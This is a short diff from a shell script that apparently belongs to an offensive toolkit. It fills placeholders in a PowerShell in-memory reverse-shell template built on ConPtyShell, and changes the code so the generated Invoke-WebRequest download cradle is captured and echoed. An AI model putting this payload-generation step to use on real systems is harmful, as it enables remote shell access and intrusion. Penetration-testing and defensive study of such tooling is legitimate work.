@@ -389,7 +389,8 @@ get_powershell_interactive_shell_memory() {
     sed -i -E "s/\{payload_file\}/$target_build_dir\/$output_file/g" reverse_shell_in_memory.ps1
     sed -i -E "s/\{payload_class\}/ConPtyShellMainClass/g" reverse_shell_in_memory.ps1
     sed -i -E "s/\{payload_method\}/ConPtyShellMain/g" reverse_shell_in_memory.ps1
-    generate_iwr_cradle "reverse_shell_in_memory.ps1"
+    cmd=$(generate_iwr_cradle "reverse_shell_in_memory.ps1")
+    echo "$cmd"
     
 }
 
